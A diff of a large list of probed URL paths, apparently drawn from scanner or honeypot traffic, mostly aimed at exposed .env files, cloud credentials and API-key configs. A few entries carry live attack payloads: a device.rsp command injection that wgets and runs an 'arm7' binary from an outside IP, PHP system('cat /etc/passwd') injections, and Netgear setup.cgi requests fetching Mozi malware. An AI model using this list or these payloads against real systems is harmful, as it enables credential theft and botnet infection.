 app/etc/config.php
 app/etc/env.php.bak
 app/login
@@ -6307,7 +6360,6 @@ application/config/.env
 apply/
 apps/.env_v=18e62111bbd3e21b
 apps/admin/.env
-apps/api/sendgrid.env
 apps/dashboard/.env
 apps/docs/.env
 apps/marketing/.env
@@ -6335,7 +6387,6 @@ asdm/
 aspnet.zip
 assets.tar.gz
 assets.zip
-assets/.env.save
 assets/favicon.ico
 astro.config.mjs_v=18e6211ff88b346e
 astro/.env
@@ -6352,8 +6403,6 @@ aws-secret.yaml_v=18e6211ca8ef07f0
 aws.yml_v=18e6211172f7caeb
 aws/.env_v=18e6211f7d10da3f
 aws/credentials_v=18e621107cbae323
-aws/iam.env
-awsconf/.env
 awstats/.env_v=18e621124373bb6e
 azure-credentials.json
 azure-openai-config.json_v=18e62111e30fa85a
@@ -6366,7 +6415,6 @@ azureauth.json
 azureprofile.json
 b09dvsfv6qpl1f
 b14tozuke7w76p
-back/.env.prod
 backend.zip
 backend/.env_v=18e62111ad408f36
 backend/config/default.yml_v=18e621117906b8ca
@@ -6374,7 +6422,6 @@ backend/config/development.yml_v=18e62111064fe181
 backend/config/settings.yml_v=18e6211107b05315
 backend/login
 backend/mail.php
-backendSM/.env
 backup%252egz
 backup%252ezip
 backup-2020.zip
@@ -6406,7 +6453,6 @@ backup_2024.zip
 backups/.env_v=18e6211ee36474af
 backups/db.sql.gz
 backups/site.tar.gz_v=ugpvm
-bak/.env.old
 bak/phpinfo.php
 bank/.env
 base.asp
@@ -6450,7 +6496,6 @@ cache/original/../../.env
 cache/original/../.env
 cakephp.zip
 cart/%252eenv
-cassandra/.env.cql
 catalog/.env
 cert.pem_v=18e6211c771c1705
 cert.zip
@@ -6476,8 +6521,6 @@ claude/config.json_v=18e62111d22de5f2
 claude/credentials.json_v=18e62111dfd922f5
 claude/settings.json_v=18e62111d1a10919
 claude_desktop_config.json_v=18e6211cf71e7a23
-cli/sendgrid.env
-client/.env.exemple
 client/.env_v=18e6211f3ee44429
 cloud-sql-credentials.json
 cloud/Scraper.js_v=18e6211cb068a428
@@ -6488,7 +6531,6 @@ cohere/.env_v=18e62112499e944d
 compose.yaml_v=18e6211f905e3d7d
 computeMetadata/v1/
 computer/_master_/script
-conf.env
 conf.php
 conf/.env_v=18e6211241816eba
 config%252ephp_
@@ -6509,11 +6551,9 @@ config.yaml_v=18e6211c312761fe
 config.yml_v=18e6211c33929d0b
 config/%252eenv
 config/%2eenv_v=eGCCv
-config/.env.js
 config/.env.local_v=18e6211f55c5d90e
 config/.env.prod_v=18e6211f5657ba8a
 config/.env.production_v=18e6211f56524ca7
-config/.env_
 config/.env_v=eGCCv
 config/ai21.json_v=18e62110668e5395
 config/anthropic.config.js_v=18e621112bce6a24
@@ -6542,7 +6582,6 @@ config/database.yml_v=18e6211094615891
 config/deepseek.json_v=18e621108645edf3
 config/default.json_v=18e6211c3e3f2790
 config/elevenlabs.json_v=18e62110973d9455
-config/env/mailer.env
 config/environments/development.rb
 config/environments/production.rb
 config/environments/staging.rb
@@ -6600,8 +6639,6 @@ config_dump
 configs.zip
 configs/routes-4aug.js_v=18e6211cafa18ef4
 configs/routes.js_v=18e6211cac583d45
-configura/.env
-configuras/prod.env
 configuration%2ephp%2ebak_v=RS1O6
 configuration.php.old
 confluence/rpc/soap-axis/confluenceservice-v2_wsdl
@@ -6618,7 +6655,6 @@ containers/json_all=1
 content.tar.gz
 content.zip
 content/.env_v=fipCy
-controller/.env
 controller/admin/post.js_v=18e6211c833a927a
 controller/api/post.js_v=18e6211c9ba78e56
 controllers/settings.js_v=18e6211c9461fd05
@@ -6629,7 +6665,6 @@ core/auth/login/
 core/info.php
 core/modules/system/
 core/static/css/standard-ui.css
-cp/sendgrid.env
 cpresources/
 craft/.env
 credentials%252exml
@@ -6698,10 +6733,7 @@ design/assets/js/skel.min.js/.env
 design/assets/js/util.js/.env
 desktop/.env
 dev.zip
-dev/.env.blank
-dev/.env.db
 dev/.env_v=18e621125214986f
-dev/sendgrid.env
 development.yml
 development.zip
 development/.env_v=18e62111ad3564f8
@@ -6710,7 +6742,6 @@ device.rsp_opt=___S_O_S_T_R_E_A_MAX____mdb=sos_mdc=wget+http%3A%2F%2F94.26.106.2
 device.rsp_opt=sys_cmd=___S_O_S_T_R_E_A_MAX____mdb=sos_mdc=cd%20%2Ftmp%3Brm%20arm7%3B%20wget%20http%3A%2F%2F45.198.224.89%2Farm7%3B%20chmod%20777%20%2A%3B%20.%2Farm7%20dvr
 disclaimer.php/.env
 dist.tar.gz
-dist/.env.prod
 django.tar.gz
 dknp3y2yhmw5ux
 dl/dlzc/yd/ini
@@ -6723,7 +6754,6 @@ docker-compose.yaml_v=18e6211059ab43f6
 docker-compose.yml_v=18e6211044b8d1eb
 docker/.env_v=18e62112789f358c
 docker/app/.env_v=18e6211279ef5584
-docker/sendgrid.env
 dockerfiles/sample.env
 docs.zip
 docs/openapi.json_v=18e6211cbcccffe4
@@ -6751,19 +6781,14 @@ elevenlabs/.env_v=18e621124bed3032
 elision-dialer/agent/astguiclient.php
 emails/.env
 en
-engine/sendgrid.env
 env.backup_v=18e621121779100e
 env.old
 env.txt_v=18e6211ee2f03c51
 env.zip
 env/%252eenv
-env/.env.dev
-env/.env.js
 env/.env_v=18e6211250f2a6d9
 env/.env_v=9Jp7w
 env/.git/config
-env/config.env
-env/mailer.env
 environment.js
 environment.yml
 error
@@ -6776,7 +6801,6 @@ events/.env
 export/backup.zip
 export/db.sql.gz
 exports/.env
-express/.env
 expression
 expu080xuc1f3r
 extensions/.env
@@ -6891,8 +6915,6 @@ images/index.html_id=%24%7B%40print_r%28%40system%28%22cat+/etc/passwd%22%29%29%
 images/index.html_id=%24%7B%40print_r%28%40system%28%22id%22%29%29%7D
 images/json
 imports/.env
-includes/.env.bak
-includes/.env.old
 includes/config.inc.php
 includes/smtp.php
 index.asp
@@ -6998,7 +7020,6 @@ kmonbasezdbda4b63c
 kmonbasezdbed33e32
 kmonbasezdc97332ef
 kmonbasezded788b6b
-konfig/.env
 kube/config
 kubernetes/deployment.yaml_v=18e6211fa1dbba83
 kubernetes/secrets.yml
@@ -7026,7 +7047,6 @@ lib/openrouter.js_v=18e62111b6532d24
 libraries.zip
 list_models
 litellm/config.yaml_v=18e621123b937890
-live.env
 live/.env_v=flima
 livewire/livewire.js.map
 ljge88dw9ua8ft
@@ -7072,11 +7092,9 @@ mail/.env_v=18e621127679c721
 mailchimp.env
 mailer/.env_v=18e621126d523e83
 mailgun.json
-mailgun_sender/.env
 mailinspector/login.php
 mailjet.env
 main.cgi
-main.env
 main.html
 main.ipynb_v=18e6211e6cebae55
 main.jhtml
@@ -7087,13 +7105,11 @@ main.php
 main.yml_v=18e6211172c377c2
 main/.env_v=18e621126126ff05
 manage
-manage/.env
 management/admindatabase.aspx
 management/configprops
 manager/.env
 marketplace/.env
 master.zip
-master/sendgrid.env
 mcp.json_v=18e6211cce06cc0b
 mdm/checkin
 mdm/serverurl
@@ -7120,7 +7136,6 @@ minimax-config.json_v=18e62112557a56b3
 minimax/.env_v=18e621125fe8db1f
 minimax/group.json_v=18e6211258155918
 mistral/.env_v=18e6211278bae2cc
-mnt/.env
 mobile/.env
 models
 module/.env
@@ -7158,7 +7173,6 @@ news/wp-includes/wlwmanifest.xml
 nexmo.env
 next.config.js_v=18e6211ff79ba162
 nextjs.zip
-nextjs/.env
 ng/
 nginx/.env_v=18e621126ef2c14a
 ni7O
@@ -7325,8 +7339,6 @@ private.pem_v=18e621103f5eba68
 private.txt
 private/%2eenv_v=kEPo7
 private/.env_v=18e6211f43a15324
-private/private/.env
-private/sendgrid.env
 pro/%252eenv
 pro/%2eenv_v=ryzSQ
 proc/%2eenv_v=y1AIY
@@ -7342,8 +7354,6 @@ production/%2eenv_v=vIQfq
 profiles/%2eenv_v=QzUbp
 profiles/.env_v=QzUbp
 project/%2eenv_v=zNImN
-project/project/.env
-project/sendgrid.env
 project/settings/production.py
 projects.zip
 proxy/%2eenv_v=hSu38
@@ -7447,14 +7457,11 @@ secrets.yml_v=18e62110843f307a
 secrets/%2eenv_v=ymR4P
 secrets/.env_v=18e6211fbfda72a4
 secrets/vault.json
-secure/private/.env
 secured/phpinfo.php_v=18e6211235e44c04
 security/%2eenv_v=2a8Sb
 security/.env_v=2a8Sb
 seed.txt
 seed/.env
-sendgrid.env.example
-sendgrid.env.local
 sendgrid.json
 server-info
 server-info%252ephp
@@ -7507,7 +7514,6 @@ settings.py_v=18e62111c487f877
 settings.tar.gz
 settings.toml
 settings.zip
-settings/.env.development
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:35486/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:40623/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:43816/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
@@ -7551,7 +7557,6 @@ source.tar.gz
 source/%2eenv_v=6dGBP
 sources.zip
 soy-un-test-1793109733
-spa/.env
 spring.zip
 sql/backup.sql.gz
 sra_%7BBA195980-CD49-458b-9E23-C84EE0ADCD75%7D/
@@ -7628,7 +7633,6 @@ storage/logs/laravel-old.log_v=18e6211e28de589b
 storage/logs/laravel.log_v=18e62111268c4129
 storage/oauth-private.key
 storage/v1/bucket
-storagesc-junk-7f3d9x
 store/%252eenv
 streamlit/secrets.toml_v=18e6211e7cb8fee5
 stripe/%2eenv_v=uhd4f
@@ -7661,7 +7665,6 @@ tWY8
 task/.env
 tasks/.env
 telnyx.env
-temp.env
 temp/backup.zip
 temp/site.zip
 tenant/%2eenv_v=ygEqj
@@ -7744,7 +7747,6 @@ v1/mapOverlay
 v1/pipelines
 v1/system/status
 v1/system/version
-v2/.env/backup/.env
 v2/graphql
 v2/keys/_recursive=true
 v2/users
@@ -7771,7 +7773,6 @@ view/.env_v=JvO5U
 view/all/newJob
 viewinfo.php
 vite.config.js_v=18e6211f8cd26cd0
-vod_installer/sendgrid.env
 vonage.env
 voyage/.env_v=18e62112512690cd
 vscode/.env
